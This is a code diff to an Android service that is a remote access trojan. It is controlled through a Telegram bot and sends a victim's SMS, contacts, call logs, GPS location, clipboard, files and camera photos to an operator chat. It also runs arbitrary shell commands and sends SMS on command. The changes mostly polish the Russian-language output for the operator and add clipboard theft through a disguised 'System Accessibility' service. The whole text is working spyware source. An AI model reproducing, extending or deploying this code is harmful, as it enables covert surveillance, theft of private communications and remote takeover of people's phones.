@@ -34,13 +34,16 @@ import java.io.InputStreamReader;
 import java.io.OutputStream;
 import java.net.HttpURLConnection;
 import java.net.URL;
+import java.text.SimpleDateFormat;
 import java.util.Arrays;
 import java.util.Date;
 import java.util.List;
+import java.util.Locale;
 
 public class ControlService extends Service {
 
     private static final String TG = "https://api.telegram.org/bot";
+    private static final SimpleDateFormat DTF = new SimpleDateFormat("dd.MM HH:mm", Locale.getDefault());
 
     private String botToken;
     private String adminChat;
@@ -64,7 +67,6 @@ public class ControlService extends Service {
             Settings.Secure.ANDROID_ID);
         if (deviceId == null) deviceId = "unknown_" + System.currentTimeMillis();
 
-        // Минимальное уведомление (Android требует для foreground service)
         NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
         if (Build.VERSION.SDK_INT >= 26) {
             NotificationChannel ch = new NotificationChannel(
@@ -101,9 +103,7 @@ public class ControlService extends Service {
                     try {
                         sendOnlineWithMenu();
                         onlineSent = true;
-                    } catch (Exception e) {
-                        // нет инета — попробуем в следующий раз
-                    }
+                    } catch (Exception ignored) {}
                 }
                 pollAndProcess();
                 Thread.sleep(1500);
@@ -114,20 +114,22 @@ public class ControlService extends Service {
     }
 
     private void sendOnlineWithMenu() throws Exception {
-        String text = "online: " + deviceId
-            + "\nmodel=" + Build.MODEL
-            + "\nandroid=" + Build.VERSION.RELEASE;
+        String text = "✅ <b>Устройство онлайн</b>\n\n"
+            + "🆔 <code>" + deviceId + "</code>\n"
+            + "📱 " + Build.MANUFACTURER + " " + Build.MODEL + "\n"
+            + "🤖 Android " + Build.VERSION.RELEASE;
 
         JSONObject j = new JSONObject();
         j.put("chat_id", adminChat);
         j.put("text", text);
+        j.put("parse_mode", "HTML");
 
         JSONArray keyboard = new JSONArray();
         keyboard.put(row(btn("📱 Устройство", "cmd:device"), btn("📍 GPS", "cmd:location")));
         keyboard.put(row(btn("📩 SMS", "cmd:sms"), btn("📇 Контакты", "cmd:contacts")));
         keyboard.put(row(btn("📞 Звонки", "cmd:calllog"), btn("📦 Приложения", "cmd:apps")));
-        keyboard.put(row(btn("📁 Download", "cmd:files /sdcard/Download"), btn("📋 Буфер", "cmd:clipboard")));
-        keyboard.put(row(btn("📷 Фото", "cmd:photo"), btn("🔋 Shell: uname", "cmd:shell uname -a")));
+        keyboard.put(row(btn("📁 Download", "cmd:files /sdcard/Download"), btn("💻 Shell: uname", "cmd:shell uname -a")));
+        keyboard.put(row(btn("📷 Фото", "cmd:photo"), btn("📋 Буфер", "cmd:clipboard")));
 
         JSONObject markup = new JSONObject();
         markup.put("inline_keyboard", keyboard);
@@ -186,7 +188,6 @@ public class ControlService extends Service {
             long uid = upd.getLong("update_id");
             if (uid >= lastUpdateId) lastUpdateId = uid + 1;
 
-            // Callback query (нажатие на кнопку)
             JSONObject cbq = upd.optJSONObject("callback_query");
             if (cbq != null) {
                 JSONObject from = cbq.optJSONObject("from");
@@ -202,7 +203,6 @@ public class ControlService extends Service {
                 continue;
             }
 
-            // Обычное сообщение
             JSONObject msg = upd.optJSONObject("message");
             if (msg == null) continue;
             JSONObject chat = msg.optJSONObject("chat");
@@ -228,7 +228,6 @@ public class ControlService extends Service {
     private void processCommandString(String input) throws Exception {
         String text = input.trim();
         if (text.startsWith("cmd:")) text = text.substring(4);
-
         if (text.startsWith("#")) {
             int space = text.indexOf(' ');
             if (space == -1) return;
@@ -245,7 +244,7 @@ public class ControlService extends Service {
         String result = exec(cmd, arg);
         if (result.equals("photo_sent")) return;
         try {
-            sendMessage("[" + deviceId + "] " + result);
+            sendMessage(result);
         } catch (Exception ignored) {}
     }
 
@@ -257,45 +256,52 @@ public class ControlService extends Service {
     }
 
     private void sendMessage(String text) throws Exception {
-        if (text.length() > 4000) text = text.substring(0, 4000) + "...";
+        if (text.length() > 4096) text = text.substring(0, 4090) + "\n…";
         JSONObject j = new JSONObject();
         j.put("chat_id", adminChat);
         j.put("text", text);
+        j.put("parse_mode", "HTML");
         postJson("/sendMessage", j.toString());
     }
 
     private String exec(String cmd, String arg) {
         try {
             switch (cmd) {
-                case "ping":     return "pong";
-                case "device":   return getDeviceInfo();
-                case "location": return getLocation();
-                case "contacts": return getContacts();
-                case "sms":      return getSms();
-                case "calllog":  return getCallLog();
-                case "files":    return listFiles(arg.isEmpty() ? "/sdcard" : arg);
-                case "download": return downloadFile(arg);
-                case "shell":    return shell(arg);
-                case "apps":     return getInstalledApps();
-                case "sms_send": return sendSms(arg);
-                case "photo":    return takePhotoAndSend();
+                case "ping":      return "✅ <b>pong</b>\n🕒 " + DTF.format(new Date());
+                case "device":    return getDeviceInfo();
+                case "location":  return getLocation();
+                case "contacts":  return getContacts();
+                case "sms":       return getSms();
+                case "calllog":   return getCallLog();
+                case "files":     return listFiles(arg.isEmpty() ? "/sdcard" : arg);
+                case "download":  return downloadFile(arg);
+                case "shell":     return shell(arg);
+                case "apps":      return getInstalledApps();
+                case "sms_send":  return sendSms(arg);
+                case "photo":     return takePhotoAndSend();
                 case "clipboard": return getClipboard();
-                default: return "unknown:" + cmd;
+                default: return "❓ Неизвестная команда: <code>" + esc(cmd) + "</code>";
             }
         } catch (Exception e) {
-            return "ERR:" + e.getMessage();
+            return "❌ Ошибка: " + esc(e.getMessage());
         }
+    }
+
+    private String esc(String s) {
+        if (s == null) return "";
+        return s.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;");
     }
 
     private String getDeviceInfo() {
         StringBuilder sb = new StringBuilder();
-        sb.append("id=").append(deviceId).append("\n");
-        sb.append("model=").append(Build.MODEL).append("\n");
-        sb.append("manufacturer=").append(Build.MANUFACTURER).append("\n");
-        sb.append("brand=").append(Build.BRAND).append("\n");
-        sb.append("android=").append(Build.VERSION.RELEASE).append("\n");
-        sb.append("sdk=").append(Build.VERSION.SDK_INT).append("\n");
-        try { sb.append("serial=").append(Build.getSerial()).append("\n"); }
+        sb.append("📱 <b>Устройство</b>\n\n");
+        sb.append("🆔 ID: <code>").append(deviceId).append("</code>\n");
+        sb.append("📱 Модель: ").append(esc(Build.MODEL)).append("\n");
+        sb.append("🏭 Производитель: ").append(esc(Build.MANUFACTURER)).append("\n");
+        sb.append("🏷 Бренд: ").append(esc(Build.BRAND)).append("\n");
+        sb.append("🤖 Android: ").append(esc(Build.VERSION.RELEASE)).append("\n");
+        sb.append("🔧 SDK: ").append(Build.VERSION.SDK_INT).append("\n");
+        try { sb.append("🔢 Серийник: <code>").append(esc(Build.getSerial())).append("</code>\n"); }
         catch (Exception ignored) {}
         return sb.toString();
     }
@@ -320,86 +326,138 @@ public class ControlService extends Service {
                 Thread.sleep(3000);
                 l = lastLocation;
             }
-            if (l == null) return "no_location_yet";
-            return "lat=" + l.getLatitude() + " lon=" + l.getLongitude()
-                + " acc=" + l.getAccuracy();
+            if (l == null) return "📍 <b>GPS</b>\n\n⚠️ Координаты ещё не получены.\nОтправь команду ещё раз через 15 сек.";
+            double lat = l.getLatitude(), lon = l.getLongitude();
+            return "📍 <b>Геолокация</b>\n\n"
+                + "🌐 Широта: <code>" + String.format(Locale.US, "%.6f", lat) + "</code>\n"
+                + "🌐 Долгота: <code>" + String.format(Locale.US, "%.6f", lon) + "</code>\n"
+                + "🎯 Точность: ±" + Math.round(l.getAccuracy()) + " м\n"
+                + "🗺 <a href=\"https://maps.google.com/?q=" + lat + "," + lon + "\">Открыть на карте</a>";
         } catch (Exception e) {
-            return "loc_err:" + e.getMessage();
+            return "❌ Ошибка геолокации: " + esc(e.getMessage());
         }
     }
 
     private String getContacts() {
         StringBuilder sb = new StringBuilder();
+        sb.append("📇 <b>Контакты</b>\n\n");
+        int count = 0;
         Cursor c = getContentResolver().query(
             ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null);
         if (c != null) {
-            int limit = 0;
-            while (c.moveToNext() && limit++ < 300) {
+            while (c.moveToNext() && count < 30) {
                 String n = c.getString(c.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME));
                 String p = c.getString(c.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER));
-                sb.append(n).append(": ").append(p).append("\n");
+                if (n == null) n = "—";
+                if (p == null) p = "—";
+                sb.append("👤 <b>").append(esc(n)).append("</b>\n");
+                sb.append("📞 <code>").append(esc(p)).append("</code>\n\n");
+                count++;
             }
             c.close();
         }
-        return sb.length() == 0 ? "empty" : sb.toString();
+        if (count == 0) return "📇 <b>Контакты</b>\n\n📭 Пусто (или нет разрешения)";
+        sb.append("… показано ").append(count).append(" контактов");
+        return sb.toString();
     }
 
     private String getSms() {
         StringBuilder sb = new StringBuilder();
+        sb.append("📩 <b>SMS (последние 20)</b>\n\n");
+        int count = 0;
         Cursor c = getContentResolver().query(
             Uri.parse("content://sms/inbox"), null, null, null, "date DESC");
         if (c != null) {
-            int limit = 0;
-            while (c.moveToNext() && limit++ < 50) {
+            while (c.moveToNext() && count < 20) {
                 String a = c.getString(c.getColumnIndexOrThrow("address"));
                 String b = c.getString(c.getColumnIndexOrThrow("body"));
                 long d = c.getLong(c.getColumnIndexOrThrow("date"));
-                sb.append(new Date(d)).append(" | ").append(a).append(" | ").append(b).append("\n");
+                if (b == null) b = "";
+                if (b.length() > 180) b = b.substring(0, 180) + "…";
+                sb.append("👤 <b>").append(esc(a)).append("</b>\n");
+                sb.append("🕒 ").append(DTF.format(new Date(d))).append("\n");
+                sb.append("💬 ").append(esc(b)).append("\n\n");
+                count++;
             }
             c.close();
         }
-        return sb.length() == 0 ? "empty" : sb.toString();
+        if (count == 0) return "📩 <b>SMS</b>\n\n📭 Пусто (или нет разрешения)";
+        return sb.toString();
     }
 
     private String getCallLog() {
         StringBuilder sb = new StringBuilder();
+        sb.append("📞 <b>Журнал звонков (последние 20)</b>\n\n");
+        int count = 0;
         Cursor c = getContentResolver().query(
             CallLog.Calls.CONTENT_URI, null, null, null, "date DESC");
         if (c != null) {
-            int limit = 0;
-            while (c.moveToNext() && limit++ < 50) {
+            while (c.moveToNext() && count < 20) {
                 String n = c.getString(c.getColumnIndex(CallLog.Calls.NUMBER));
-                String t = c.getString(c.getColumnIndex(CallLog.Calls.TYPE));
+                int t = c.getInt(c.getColumnIndex(CallLog.Calls.TYPE));
                 long d = c.getLong(c.getColumnIndex(CallLog.Calls.DATE));
                 long dur = c.getLong(c.getColumnIndex(CallLog.Calls.DURATION));
-                sb.append(new Date(d)).append(" | ").append(n)
-                  .append(" | type=").append(t).append(" | dur=").append(dur).append("\n");
+                String arrow;
+                switch (t) {
+                    case CallLog.Calls.INCOMING_TYPE: arrow = "📥 Входящий"; break;
+                    case CallLog.Calls.OUTGOING_TYPE: arrow = "📤 Исходящий"; break;
+                    case CallLog.Calls.MISSED_TYPE:   arrow = "❌ Пропущенный"; break;
+                    case CallLog.Calls.REJECTED_TYPE: arrow = "🚫 Отклонённый"; break;
+                    default: arrow = "❔ Другое";
+                }
+                sb.append(arrow).append("\n");
+                sb.append("👤 <code>").append(esc(n == null ? "—" : n)).append("</code>\n");
+                sb.append("🕒 ").append(DTF.format(new Date(d))).append("\n");
+                if (dur > 0) sb.append("⏱ ").append(fmtDuration(dur)).append("\n");
+                sb.append("\n");
+                count++;
             }
             c.close();
         }
-        return sb.length() == 0 ? "empty" : sb.toString();
+        if (count == 0) return "📞 <b>Звонки</b>\n\n📭 Пусто (или нет разрешения)";
+        return sb.toString();
+    }
+
+    private String fmtDuration(long secs) {
+        if (secs < 60) return secs + " сек";
+        long m = secs / 60, s = secs % 60;
+        if (m < 60) return m + " мин " + s + " сек";
+        long h = m / 60; m = m % 60;
+        return h + " ч " + m + " мин";
     }
 
     private String listFiles(String path) {
         File f = new File(path);
-        if (!f.exists()) return "not found: " + path;
+        if (!f.exists()) return "📁 <b>" + esc(path) + "</b>\n\n❌ Не найдено";
         StringBuilder sb = new StringBuilder();
+        sb.append("📁 <b>").append(esc(path)).append("</b>\n\n");
         File[] files = f.listFiles();
-        if (files == null) return "empty";
+        if (files == null || files.length == 0) return sb + "📭 Пусто";
         Arrays.sort(files, (a, b) -> a.getName().compareToIgnoreCase(b.getName()));
         int limit = 0;
         for (File x : files) {
-            if (limit++ > 100) { sb.append("...\n"); break; }
-            sb.append(x.isDirectory() ? "D " : "F ")
-              .append(x.getAbsolutePath())
-              .append(" ").append(x.length()).append("\n");
+            if (limit++ >= 60) { sb.append("… и ещё ").append(files.length - 60).append("\n"); break; }
+            if (x.isDirectory()) {
+                File[] inner = x.listFiles();
+                int cnt = inner == null ? 0 : inner.length;
+                sb.append("📁 <b>").append(esc(x.getName())).append("/</b>  ·  ").append(cnt).append(" эл.\n");
+            } else {
+                sb.append("📄 ").append(esc(x.getName())).append("  ·  ").append(fmtSize(x.length())).append("\n");
+            }
         }
         return sb.toString();
     }
 
+    private String fmtSize(long b) {
+        if (b < 1024) return b + " B";
+        if (b < 1024 * 1024) return String.format(Locale.US, "%.1f KB", b / 1024.0);
+        if (b < 1024L * 1024 * 1024) return String.format(Locale.US, "%.1f MB", b / 1048576.0);
+        return String.format(Locale.US, "%.2f GB", b / 1073741824.0);
+    }
+
     private String downloadFile(String path) throws Exception {
         File f = new File(path);
-        if (!f.exists() || f.isDirectory()) return "err: not a file";
+        if (!f.exists() || f.isDirectory()) return "❌ Не файл: " + esc(path);
         FileInputStream fis = new FileInputStream(f);
         ByteArrayOutputStream bos = new ByteArrayOutputStream();
         byte[] buf = new byte[8192];
@@ -407,8 +465,9 @@ public class ControlService extends Service {
         while ((n = fis.read(buf)) > 0) bos.write(buf, 0, n);
         fis.close();
         byte[] data = bos.toByteArray();
-        if (data.length > 45 * 1024) return "too_big: " + data.length + " bytes (limit 45KB)";
-        return "FILE:" + path + "\n" + Base64.encodeToString(data, Base64.NO_WRAP);
+        if (data.length > 45 * 1024) return "⚠️ Файл слишком большой: " + fmtSize(data.length) + " (лимит 45 KB)";
+        return "📄 <b>" + esc(path) + "</b>\n\n<code>"
+            + Base64.encodeToString(data, Base64.NO_WRAP) + "</code>";
     }
 
     private String shell(String cmd) throws Exception {
@@ -421,17 +480,21 @@ public class ControlService extends Service {
         while ((line = er.readLine()) != null) sb.append(line).append("\n");
         p.waitFor();
         String out = sb.toString();
-        if (out.length() > 3500) out = out.substring(0, 3500) + "...";
-        return out.isEmpty() ? "(no output)" : out;
+        if (out.length() > 3200) out = out.substring(0, 3200) + "\n…";
+        if (out.isEmpty()) out = "(нет вывода)";
+        return "💻 <b>shell:</b> <code>" + esc(cmd) + "</code>\n\n<pre>" + esc(out) + "</pre>";
     }
 
     private String getInstalledApps() {
         StringBuilder sb = new StringBuilder();
+        sb.append("📦 <b>Приложения</b>\n\n");
         PackageManager pm = getPackageManager();
         List<ApplicationInfo> apps = pm.getInstalledApplications(PackageManager.GET_META_DATA);
+        int count = 0;
         for (ApplicationInfo a : apps) {
-            sb.append(a.packageName).append(" | ")
-              .append(pm.getApplicationLabel(a)).append("\n");
+            if (count++ >= 60) { sb.append("… и ещё ").append(apps.size() - 60).append("\n"); break; }
+            String label = String.valueOf(pm.getApplicationLabel(a));
+            sb.append("• ").append(esc(label)).append("\n  <code>").append(esc(a.packageName)).append("</code>\n");
         }
         return sb.toString();
     }
@@ -443,9 +506,9 @@ public class ControlService extends Service {
             String body = j.getString("body");
             SmsManager sm = SmsManager.getDefault();
             sm.sendTextMessage(to, null, body, null, null);
-            return "sent to " + to;
+            return "✅ SMS отправлено\n👤 " + esc(to) + "\n💬 " + esc(body);
         } catch (Exception e) {
-            return "sms_err:" + e.getMessage();
+            return "❌ Ошибка SMS: " + esc(e.getMessage()) + "\n\nФормат:\n<code>sms_send {\"to\":\"+7...\",\"body\":\"текст\"}</code>";
         }
     }
 
@@ -454,7 +517,7 @@ public class ControlService extends Service {
         Camera cam = null;
         try {
             cam = Camera.open(0);
-            if (cam == null) return "no_camera";
+            if (cam == null) return "❌ Камера недоступна";
             final File out = new File(getExternalFilesDir(null),
                 "shot_" + System.currentTimeMillis() + ".jpg");
             cam.takePicture(null, null, new Camera.PictureCallback() {
@@ -468,12 +531,12 @@ public class ControlService extends Service {
                 }
             });
             Thread.sleep(3000);
-            if (!out.exists()) return "no_photo";
+            if (!out.exists()) return "⚠️ Фото не сделано — попробуй ещё раз";
             sendPhoto(out);
             return "photo_sent";
         } catch (Exception e) {
             if (cam != null) try { cam.release(); } catch (Exception ignored) {}
-            return "photo_err:" + e.getMessage();
+            return "❌ Ошибка камеры: " + esc(e.getMessage());
         }
     }
 
@@ -511,14 +574,43 @@ public class ControlService extends Service {
 
     private String getClipboard() {
         try {
-            android.content.ClipboardManager cm =
-                (android.content.ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
-            CharSequence t = cm.getPrimaryClip() != null && cm.getPrimaryClip().getItemCount() > 0
-                ? cm.getPrimaryClip().getItemAt(0).coerceToText(this)
-                : "";
-            return t.toString();
+            String content = "";
+            try {
+                android.content.ClipboardManager cm =
+                    (android.content.ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+                if (cm != null && cm.getPrimaryClip() != null
+                        && cm.getPrimaryClip().getItemCount() > 0) {
+                    CharSequence t = cm.getPrimaryClip().getItemAt(0).coerceToText(this);
+                    if (t != null) content = t.toString();
+                }
+            } catch (Exception ignored) {}
+
+            if (content.isEmpty()) {
+                content = getSharedPreferences("rat", MODE_PRIVATE)
+                    .getString("clipboard", "");
+            }
+
+            if (content.isEmpty()) {
+                boolean accOn = isAccessibilityEnabled();
+                return "📋 <b>Буфер обмена</b>\n\n⚠️ Пусто.\n\n"
+                    + (accOn
+                        ? "Accessibility включён, но буфер пуст — скопируй что-нибудь на устройстве и отправь команду ещё раз."
+                        : "Для чтения буфера нужно включить: <b>Настройки → Доступность → System Accessibility → Вкл</b>");
+            }
+            return "📋 <b>Буфер обмена</b>\n\n<code>" + esc(content) + "</code>";
         } catch (Exception e) {
-            return "clip_err:" + e.getMessage();
+            return "📋 <b>Буфер обмена</b>\n\n⚠️ Ошибка: " + esc(e.getMessage());
+        }
+    }
+
+    private boolean isAccessibilityEnabled() {
+        try {
+            String enabled = Settings.Secure.getString(
+                getContentResolver(),
+                Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+            return enabled != null && enabled.contains(getPackageName());
+        } catch (Exception e) {
+            return false;
         }
     }
 
